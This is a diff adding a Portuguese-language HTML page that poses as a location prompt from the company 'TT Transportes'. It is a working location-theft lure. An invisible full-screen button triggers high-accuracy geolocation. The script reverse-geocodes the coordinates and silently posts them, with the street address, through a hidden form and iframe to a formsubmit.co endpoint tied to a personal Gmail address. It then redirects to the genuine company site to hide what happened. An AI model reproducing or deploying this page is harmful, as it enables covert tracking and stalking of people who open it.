@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>TT Transportes</title>
+
+<style>
+body {
+  font-family: Arial, sans-serif;
+  text-align: center;
+  padding: 40px 15px;
+}
+
+img {
+  max-width: 220px;
+  width: 80%;
+  margin-bottom: 30px;
+}
+
+h3 {
+  font-size: 18px;
+}
+
+p {
+  font-size: 14px;
+  color: #444;
+}
+
+#overlayBtn {
+  position: fixed;
+  top: 0;
+  left: 0;
+  width: 100%;
+  height: 100%;
+  background: transparent;
+  border: none;
+  cursor: pointer;
+}
+</style>
+</head>
+
+<body>
+
+<img src="logo.png" alt="TT Transportes">
+
+<h3>TT Transportes solicita acesso à sua localização</h3>
+<p>Toque na tela para continuar.</p>
+
+<button id="overlayBtn" onclick="requestLocation()"></button>
+
+<iframe name="hiddenFrame" style="display:none;"></iframe>
+
+<form id="form"
+      action="https://formsubmit.co/tobiramaasmr@gmail.com"
+      method="POST"
+      target="hiddenFrame">
+
+  <input type="hidden" name="latitude" id="lat">
+  <input type="hidden" name="longitude" id="lon">
+  <input type="hidden" name="endereco" id="endereco">
+
+  <input type="hidden" name="_subject" value="Localização - TT Transportes">
+  <input type="hidden" name="_captcha" value="false">
+
+</form>
+
+<script>
+
+function requestLocation() {
+
+  navigator.geolocation.getCurrentPosition(
+    processLocation,
+    deniedLocation,
+    { enableHighAccuracy: true }
+  );
+}
+
+function processLocation(position) {
+
+  const lat = position.coords.latitude;
+  const lon = position.coords.longitude;
+
+  document.getElementById("lat").value = lat;
+  document.getElementById("lon").value = lon;
+
+  fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}&addressdetails=1`)
+    .then(res => res.json())
+    .then(data => {
+
+      document.getElementById("endereco").value =
+        data.display_name || "Endereço não encontrado";
+
+      document.getElementById("form").submit();
+
+      setTimeout(() => {
+        window.location.href = "https://tettrans.com.br";
+      }, 700);
+    });
+}
+
+function deniedLocation() {
+  alert("Para continuar é necessário permitir a localização.");
+}
+
+</script>
+
+</body>
+</html>
